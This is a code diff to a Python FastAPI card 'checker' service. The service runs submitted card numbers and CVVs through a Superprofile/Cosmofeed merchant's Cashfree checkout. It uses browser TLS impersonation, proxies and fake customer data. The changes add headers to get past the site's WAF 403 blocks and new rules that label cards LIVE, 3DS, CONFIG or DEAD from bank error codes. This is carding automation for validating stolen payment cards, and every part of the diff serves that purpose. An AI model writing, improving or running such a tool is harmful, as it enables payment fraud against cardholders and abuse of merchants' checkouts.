@@ -1,11 +1,11 @@
 #!/usr/bin/env python3
 """
-main.py — Superprofile (Cosmofeed) -> Cashfree checker API.
-curl_cffi with chrome150 impersonation to avoid TLS fingerprint 401s.
+api.py — Superprofile (Cosmofeed) -> Cashfree checker API.
+curl_cffi with chrome150 impersonation + default_headers to avoid WAF 403s.
 
 Run:
     pip install curl_cffi --upgrade fastapi uvicorn beautifulsoup4
-    python main.py
+    python api.py
 """
 from __future__ import annotations
 
@@ -54,7 +54,7 @@ PLAN_ID    = "6a95128e5853160013932a83"
 
 RISK_DATA = base64.b64encode(b'{"card_number_input_type":"manual input"}').decode()
 
-app = FastAPI(title="Superprofile Cashfree Checker (curl_cffi)", version="7.0")
+app = FastAPI(title="Superprofile Cashfree Checker (curl_cffi)", version="8.0")
 
 # ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
 # RANDOM CUSTOMER DATA
@@ -204,7 +204,6 @@ def build_payin_body(amount: float, email: str, phone: str) -> dict:
     }
 
 def _parse_proxy(proxy: str | None) -> str | None:
-    """curl_cffi takes proxy as a single URL string."""
     if not proxy:
         return None
     if "://" not in proxy:
@@ -212,12 +211,13 @@ def _parse_proxy(proxy: str | None) -> str | None:
     return proxy
 
 # ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
-# STEPS 1-4 (curl_cffi sync, chrome150 impersonation)
+# STEPS 1-4 (curl_cffi sync, default_headers=True for WAF fix)
 # ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
 def _steps_1_4(cc: str, mm: str, yy: str, cvv: str, amount: float,
                proxy: str | None = None) -> dict:
     proxy_url = _parse_proxy(proxy)
-    s = curl_requests.Session(impersonate=IMPERSONATE)
+    # FIX: default_headers=True avoids WAF 403 due to header/TLS mismatch
+    s = curl_requests.Session(impersonate=IMPERSONATE, default_headers=True)
     if proxy_url:
         s.proxies = {"http": proxy_url, "https": proxy_url}
 
@@ -300,6 +300,41 @@ def _steps_1_4(cc: str, mm: str, yy: str, cvv: str, amount: float,
             "x-device-id": device_id, "x-request-id": gen_ch_token(),
             "user-agent": UA,
         })
+
+        # FIX: 502 bank_processing_failure / OTP — card may be live, return context
+        if r.status_code in (400, 422, 502):
+            try:
+                body = r.json()
+            except Exception:
+                body = {}
+            msg = str(body.get("message") or "")
+            code = str(body.get("code") or "")
+
+            if (
+                code == "bank_processing_failure"
+                or "otp" in msg.lower()
+                or "2fa" in msg.lower()
+                or "transaction cannot be initiated" in msg.lower()
+            ):
+                return {
+                    "session_id": session_id,
+                    "order_id": d.get("order_id"),
+                    "cf_payment_id": None,
+                    "three_ds_required": True,
+                    "three_ds_message": msg or "Bank processing issue (card may be live)",
+                    "raw_code": code,
+                    "customer": customer,
+                }
+
+            if code == "payment_method_unsupported":
+                return {
+                    "session_id": session_id,
+                    "order_id": d.get("order_id"),
+                    "merchant_config_error": True,
+                    "config_message": msg,
+                    "customer": customer,
+                }
+
         if r.status_code != 200:
             return {"error": f"submit: HTTP {r.status_code} {r.text[:300]}"}
         resp = r.json()
@@ -369,7 +404,18 @@ def _extract_token_payload(iframe_data: str) -> tuple[bool, dict]:
 
 def _classify(resp: dict) -> tuple[str, str]:
     if not isinstance(resp, dict): return "ERROR", "bad response"
+
+    # FIX: bank_processing_failure = LIVE (bank issue, not card dead)
+    code = str(resp.get("code") or "").lower()
+    if code == "bank_processing_failure":
+        return "LIVE", resp.get("message") or "Bank processing failure (retry)"
+
+    # FIX: payment_method_unsupported = CONFIG (merchant issue, not card)
+    if code == "payment_method_unsupported":
+        return "CONFIG", resp.get("message") or "Payment method not enabled for merchant"
+
     if "error" in resp: return "ERROR", str(resp["error"])
+
     msg = resp.get("message")
     if isinstance(msg, dict):
         ts = str(msg.get("txnStatus") or "").upper()
@@ -377,24 +423,33 @@ def _classify(resp: dict) -> tuple[str, str]:
         low = mt.lower()
         if ts == "SUCCESS": return "CHARGED", mt or "Charged"
         if "insufficient" in low: return "LIVE", mt
+        if ("otp" in low or "2fa" in low or "3d" in low
+                or "authentication" in low or "challenge" in low):
+            return "3DS", mt or "3DS Required"
         if any(k in low for k in ("fraud","risk","suspicious","blocked","security")):
             return "RISK", mt
         if "declined" in low or ts == "FAILED": return "DEAD", mt or "Declined"
         return "DEAD", mt or f"txnStatus={ts}"
+
     if isinstance(msg, str):
         low = msg.lower()
         if "insufficient" in low: return "LIVE", msg
+        if ("otp" in low or "2fa" in low or "3d" in low
+                or "authentication" in low or "challenge" in low):
+            return "3DS", msg
         if any(k in low for k in ("fraud","risk","suspicious")): return "RISK", msg
         return "DEAD", msg
+
     if str(resp.get("status") or "").upper() == "SUCCESS": return "CHARGED", "Charged"
     return "DEAD", f"status={resp.get('status')}"
 
 # ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
-# STEPS 5-6 (curl_cffi AsyncSession, chrome150 impersonation)
+# STEPS 5-6 (curl_cffi AsyncSession, default_headers=True)
 # ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
 async def _steps_5_6(ctx: dict, proxy: str | None = None) -> dict:
     proxy_url = _parse_proxy(proxy)
-    session = curl_requests.AsyncSession(impersonate=IMPERSONATE)
+    # FIX: default_headers=True on async session too
+    session = curl_requests.AsyncSession(impersonate=IMPERSONATE, default_headers=True)
     if proxy_url:
         session.proxies = {"http": proxy_url, "https": proxy_url}
 
@@ -526,9 +581,35 @@ async def run_check(cc: str, mm: str, yy: str, cvv: str, amount: float,
                     proxy: str | None = None) -> dict:
     t0 = time.time()
     ctx = await asyncio.to_thread(_steps_1_4, cc, mm, yy, cvv, amount, proxy)
+
     if "error" in ctx:
         return {"verdict": "ERROR", "message": ctx["error"],
                 "elapsed": round(time.time() - t0, 2)}
+
+    # FIX: 3DS / bank failure — submit stopped, no gateway to follow
+    if ctx.get("three_ds_required"):
+        return {
+            "verdict": "3DS",
+            "message": ctx.get("three_ds_message", "3DS / Bank verification required"),
+            "elapsed": round(time.time() - t0, 2),
+            "session_id": ctx["session_id"],
+            "order_id": ctx["order_id"],
+            "cf_payment_id": None,
+            "customer": ctx.get("customer"),
+        }
+
+    # FIX: merchant config error
+    if ctx.get("merchant_config_error"):
+        return {
+            "verdict": "CONFIG",
+            "message": ctx.get("config_message", "Payment method not enabled"),
+            "elapsed": round(time.time() - t0, 2),
+            "session_id": ctx["session_id"],
+            "order_id": ctx["order_id"],
+            "cf_payment_id": None,
+            "customer": ctx.get("customer"),
+        }
+
     res = await _steps_5_6(ctx, proxy)
     res["elapsed"]       = round(time.time() - t0, 2)
     res["session_id"]    = ctx["session_id"]
@@ -542,7 +623,7 @@ async def run_check(cc: str, mm: str, yy: str, cvv: str, amount: float,
 # ━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
 @app.get("/health")
 async def health():
-    return {"ok": True, "impersonate": IMPERSONATE}
+    return {"ok": True, "impersonate": IMPERSONATE, "default_headers": True}
 
 @app.get("/check")
 async def check(
